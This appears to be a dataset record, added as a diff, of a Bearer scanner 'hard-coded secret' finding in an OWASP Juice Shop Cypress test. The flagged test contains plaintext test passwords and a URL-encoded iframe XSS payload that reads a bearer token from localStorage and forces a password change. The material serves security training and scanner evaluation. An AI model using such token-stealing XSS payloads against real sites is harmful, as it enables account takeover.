@@ -1,0 +1,18 @@
+{
+  "case_id": "BEARER-195",
+  "scanner": "Bearer",
+  "rule_id": "javascript_lang_hardcoded_secret",
+  "rule_name": "Usage of hard-coded secret",
+  "rule_description": "## Description\n\nStoring secrets directly in your code is a security risk. Instead, opt for environment variables or a secret management system to safeguard your secrets.\n\n## Remediations\n\n- **Do not** store plaintext secrets in your code. This exposes sensitive information to unnecessary risk.\n  ```javascript\n    passport.use(new OAuth2Strategy({\n        authorizationURL: 'https://www.example.com/oauth2/authorize',\n        tokenURL: 'https://www.example.com/oauth2/token',\n        clientID: 'my-id-123',\n        clientSecret: 'shh-my-secret',\n        callbackURL: 'http://localhost:3000/auth/example/callback'\n      },\n      function(accessToken, refreshToken, profile, cb) {\n        User.findOrCreate({ exampleId: profile.id }, function (err, user) {\n          return cb(err, user);\n        });\n      }\n    ));\n  ```\n- **Do** use environment variables to store sensitive information such as secrets. This method keeps credentials out of your codebase and makes them easier to manage securely.\n- **Do** consider implementing a key-management system to securely handle secrets and other sensitive information. This approach provides enhanced security measures for managing and accessing credentials.\n\n## References\n\n- [OWASP hardcoded passwords](https://owasp.org/www-community/vulnerabilities/Use_of_hard-coded_password)\n- [Google Cloud Key Management Service](https://cloud.google.com/kms/docs)\n- [AWS Key Management Service](https://aws.amazon.com/kms/)",
+  "language": "typescript",
+  "file": "app.ts",
+  "line": 6,
+  "vulnerable_code": "describe('/#/privacy-security/change-password', () => {\n  describe('as Morty', () => {\n    beforeEach(() => {\n      cy.login({\n        email: 'morty',\n        password: 'focusOnScienceMorty!focusOnScience'\n      })\n      cy.visit('/#/privacy-security/change-password')\n    })\n\n    it('should be able to change password', () => {\n      cy.get('#currentPassword').focus().type('focusOnScienceMorty!focusOnScience')\n      cy.get('#newPassword').focus().type('GonorrheaCantSeeUs!')\n      cy.get('#newPasswordRepeat').focus().type('GonorrheaCantSeeUs!')\n      cy.get('#changeButton').click()\n\n      cy.get('.confirmation').should('not.be.hidden')\n    })\n  })\n\n  describe('challenge \"changePasswordBenderChallenge\"', () => {\n    it('should be able to change password via XSS-powered attack on password change without passing current password', () => {\n      cy.login({\n        email: 'bender',\n        password: 'OhG0dPlease1nsertLiquor!'\n      })\n      cy.visit(\n        '/#/search?q=%3Ciframe%20src%3D%22javascript%3Axmlhttp%20%3D%20new%20XMLHttpRequest%28%29%3B%20xmlhttp.open%28%27GET%27%2C%20%27http%3A%2F%2Flocalhost%3A3000%2Frest%2Fuser%2Fchange-password%3Fnew%3DslurmCl4ssic%26amp%3Brepeat%3DslurmCl4ssic%27%29%3B%20xmlhttp.setRequestHeader%28%27Authorization%27%2C%60Bearer%3D%24%7BlocalStorage.getItem%28%27token%27%29%7D%60%29%3B%20xmlhttp.send%28%29%3B%22%3E'\n      )\n      cy.wait(2000)\n      cy.login({ email: 'bender', password: 'slurmCl4ssic' })\n      cy.url().should('match', /\\/search/)\n\n      cy.expectChallengeSolved({ challenge: \"Change Bender's Password\" })\n    })\n  })\n})\n",
+  "source": {
+    "corpus": "juice-shop",
+    "url": "https://github.com/juice-shop/juice-shop",
+    "commit": "bbcf269708853b5b0456566e66f812e9104117cc",
+    "path": "test/cypress/e2e/changePassword.spec.ts",
+    "license": "MIT"
+  }
+}
